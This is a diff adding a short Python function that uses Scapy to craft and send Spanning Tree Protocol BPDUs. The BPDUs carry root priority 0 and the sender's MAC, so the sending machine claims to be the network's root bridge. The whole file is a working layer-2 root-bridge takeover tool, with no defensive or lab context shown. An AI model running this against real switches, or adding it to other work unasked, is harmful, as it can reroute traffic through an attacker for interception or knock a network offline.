@@ -1,0 +1,32 @@
+from scapy.all import *
+from scapy.layers.l2 import Ether, LLC, STP
+
+def send_bpdu(interface, root_priority=0, bridge_priority=0, bridge_mac="00:11:22:33:44:55"):
+    """
+    Send a BPDU with higher priority (lower number = higher priority in STP)
+    root_priority=0 means this switch claims to be ROOT
+    """
+
+    bpdu = (
+        Ether(dst="01:80:c2:00:00:00", src=bridge_mac)  # STP multicast MAC
+        / LLC(dsap=0x42, ssap=0x42, ctrl=0x03)           # LLC header for STP
+        / STP(
+            proto=0,                  # Protocol ID (always 0 for STP)
+            version=0,                # STP version (0=Classic, 2=RSTP)
+            bpdutype=0x00,            # Config BPDU
+            bpduflags=0,
+            rootid=root_priority,     # Root Bridge Priority (0 = highest)
+            rootmac=bridge_mac,       # Root Bridge MAC
+            pathcost=0,               # Path cost to root
+            bridgeid=bridge_priority, # This bridge's priority
+            bridgemac=bridge_mac,     # This bridge's MAC
+            portid=0x8001,            # Port ID
+            age=0,
+            maxage=20,
+            hellotime=2,
+            fwddelay=15
+        )
+    )
+
+    print(f"[*] Sending BPDU on {interface} with priority {root_priority}")
+    sendp(bpdu, iface=interface, verbose=True)
